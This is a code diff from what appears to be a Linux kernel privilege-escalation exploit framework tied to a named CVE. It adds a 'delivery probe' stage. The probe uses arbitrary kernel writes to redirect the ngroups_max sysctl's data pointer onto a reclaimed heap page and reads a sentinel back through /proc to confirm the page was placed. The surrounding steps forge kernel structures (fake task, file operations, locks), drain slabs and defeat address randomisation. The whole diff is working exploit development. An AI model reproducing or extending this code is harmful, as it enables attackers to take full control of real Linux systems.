@@ -530,6 +530,46 @@ namespace ghostlock::session::backend {
             return true;
         }
 
+        /* The delivery probe's read channel: `/proc/sys/kernel/ngroups_max`
+         * is a read-only (0444) proc_dointvec entry, so the read is one
+         * inline 32-bit load from whatever its `data` points at. */
+        bool read_ngroups_max(int32_t *value_out) {
+            const int fd = open("/proc/sys/kernel/ngroups_max", O_RDONLY | O_CLOEXEC);
+            if (fd < 0) return false;
+            char buf[64];
+            const ssize_t n = read(fd, buf, sizeof(buf) - 1);
+            close(fd);
+            if (n <= 0) return false;
+            buf[n] = 0;
+            char *end = nullptr;
+            const long value = strtol(buf, &end, 10);
+            if (end == buf) return false;
+            *value_out = static_cast<int32_t>(value);
+            return true;
+        }
+
+        /* One random sentinel per attempt: a stale payload from an earlier
+         * attempt carries a different value, and zero is refused so a zeroed
+         * page cannot read as delivered. */
+        uint32_t delivery_sentinel() {
+            uint32_t value = 0;
+            if (syscall(SYS_getrandom, &value, sizeof(value), 0) !=
+                static_cast<long>(sizeof(value))) {
+                struct timespec ts{};
+                clock_gettime(CLOCK_MONOTONIC, &ts);
+                value = static_cast<uint32_t>(ts.tv_nsec) ^
+                        (static_cast<uint32_t>(ts.tv_sec) << 12) ^
+                        (static_cast<uint32_t>(getpid()) << 16);
+            }
+            if (value == 0 || value == 65536) value ^= 0x5bd1e995U;
+            return value;
+        }
+
+        /* K probe writes per carrier attempt (operator decision 2026-12-12):
+         * a write miss is a safe false negative and a delivered page is worth
+         * retrying on. */
+        constexpr int32_t kDeliveryProbeAttempts = 3;
+
         /* Recover the 2 MB text slide from the sampled IPs. Every sampled IP
          * is inside text; one of the profile's slide symbols is in the same
          * function, so `ip - symbol_offset` masked down to its 2 MB page is
@@ -890,6 +930,30 @@ namespace ghostlock::session::backend {
                 stop_threads();
                 return StageResult::Failed;
             }
+            /* The delivery probe's channel and its end state (plan §3.3): the
+             * entry's data field is the write target; every path leaves it at
+             * the W1 scratch word (`alias(scratch) + 0x100`, the value W1's own
+             * write carries). */
+            const uintptr_t delivery_target =
+                    data_alias(required(umh.delivery.entry_data));
+            const uintptr_t scratch_value = data_alias(*scratch) + 0x100;
+            if (delivery_target == 0 || scratch_value == 0x100 ||
+                required(umh.delivery.entry_data) == 0) {
+                pr_warning("umh stage: delivery probe channel unresolved\n");
+                stop_threads();
+                return StageResult::Failed;
+            }
+            /* The probe must not read or write the candidate page, so it can
+             * only run on the page-free route (the profile's anchor + W1
+             * scratch). Without it attack_write would spray or reuse a page,
+             * which is the unsafe shape the probe exists to replace. */
+            if (!support::page_free_run()) {
+                pr_error("umh stage: the delivery probe needs the page-free "
+                         "route (reason=%s); refusing the stage\n",
+                         support::page_free_reason());
+                stop_threads();
+                return StageResult::Failed;
+            }
             support::CarrierPagePlan plan{};
             plan.active = true;
             plan.minor = carrier_minor;
@@ -1014,6 +1078,8 @@ namespace ghostlock::session::backend {
             for (int32_t attempt = 1;
                  attempt <= carrier_attempts && !carrier_ready; attempt++) {
                 attack::slab_drain();
+                plan.probe_off = support::kDeliveryProbeOff;
+                plan.probe_sentinel = delivery_sentinel();
                 support::arm_carrier_page(plan);
                 const memory::WriteRequest page_request =
                         memory::WriteRequest::make_value(misc_target, 1);
@@ -1059,6 +1125,89 @@ namespace ghostlock::session::backend {
                         pr_info("lab: stop after prepare, parking\n");
                         fflush(stdout);
                         for (;;) pause();
+                    }
+                }
+                /* Delivery probe (docs/analysis/kdp-delivery-oracle-plan.md
+                 * §3.3): prove the reclaimed page before anything links it.
+                 * The write is W1's page-free value shape carrying the
+                 * candidate page; the read is one inline 32-bit load from it
+                 * through the read-only ngroups_max entry. Every failure is a
+                 * safe false negative, and a miss never reaches the insert. */
+                const bool lab_skip_probe = [] {
+                    const char *v = getenv("GHOSTLOCK_LAB_SKIP_DELIVERY_PROBE");
+                    return v != nullptr && v[0] == '1';
+                }();
+                const bool lab_force_probe_miss = [] {
+                    const char *v = getenv("GHOSTLOCK_LAB_FORCE_PROBE_MISS");
+                    return v != nullptr && v[0] == '1';
+                }();
+                bool delivered = true;
+                if (!lab_skip_probe) {
+                    const uintptr_t saved_base = session.heap.current.base;
+                    const uintptr_t saved_last_mm =
+                            session.heap.current.last_mm_struct;
+                    const uintptr_t saved_lock = session.heap.current.fake_lock;
+                    const uintptr_t saved_w0 = session.heap.current.fake_w0;
+                    const uintptr_t saved_task = session.heap.current.fake_task;
+                    const uintptr_t saved_parent = session.heap.current.fake_parent;
+                    const uintptr_t saved_right = session.heap.current.fake_right;
+                    const uintptr_t saved_left = session.heap.current.fake_left;
+                    const uintptr_t saved_fops = session.heap.current.fake_fops;
+                    delivered = false;
+                    if (!lab_force_probe_miss) {
+                        for (int32_t probe = 1;
+                             probe <= kDeliveryProbeAttempts && !delivered; probe++) {
+                            const memory::WriteRequest probe_request =
+                                    memory::WriteRequest::make_value(
+                                            delivery_target,
+                                            prepared + support::kDeliveryProbeOff);
+                            (void) Cve2026_43499Policy::template attack_write<M>(
+                                    session, probe_request, "delivery probe");
+                            int32_t seen = 0;
+                            if (!read_ngroups_max(&seen)) {
+                                pr_warning("umh stage: delivery probe read "
+                                           "failed errno=%d (probe %d/%d)\n",
+                                           errno, probe, kDeliveryProbeAttempts);
+                                break;
+                            }
+                            delivered = static_cast<uint32_t>(seen) ==
+                                        plan.probe_sentinel;
+                            pr_info("umh stage: delivery probe %d/%d "
+                                    "sentinel=0x%x seen=0x%x %s\n", probe,
+                                    kDeliveryProbeAttempts,
+                                    static_cast<unsigned>(plan.probe_sentinel),
+                                    static_cast<unsigned>(
+                                            static_cast<uint32_t>(seen)),
+                                    delivered ? "delivered" : "miss");
+                        }
+                    } else {
+                        pr_warning("umh stage: delivery probe forced miss (lab)\n");
+                    }
+                    /* The entry ends at the W1 scratch on every path: one
+                     * page-free value write with the exact value W1 uses, so
+                     * nothing reads the candidate page again. */
+                    const memory::WriteRequest redirect =
+                            memory::WriteRequest::make_value(delivery_target,
+                                                             scratch_value);
+                    (void) Cve2026_43499Policy::template attack_write<M>(
+                            session, redirect, "delivery probe redirect");
+                    /* The page-free writes install a page-free layout; put
+                     * the prepared page's route state back for the insert. */
+                    session.heap.current.base = saved_base;
+                    session.heap.current.last_mm_struct = saved_last_mm;
+                    session.heap.current.fake_lock = saved_lock;
+                    session.heap.current.fake_w0 = saved_w0;
+                    session.heap.current.fake_task = saved_task;
+                    session.heap.current.fake_parent = saved_parent;
+                    session.heap.current.fake_right = saved_right;
+                    session.heap.current.fake_left = saved_left;
+                    session.heap.current.fake_fops = saved_fops;
+                    if (!delivered) {
+                        pr_warning("umh stage: delivery probe: page not "
+                                   "delivered (attempt %d/%d)\n", attempt,
+                                   carrier_attempts);
+                        support::discard_prebuilt_page();
+                        continue;
                     }
                 }
                 support::arm_page_route();
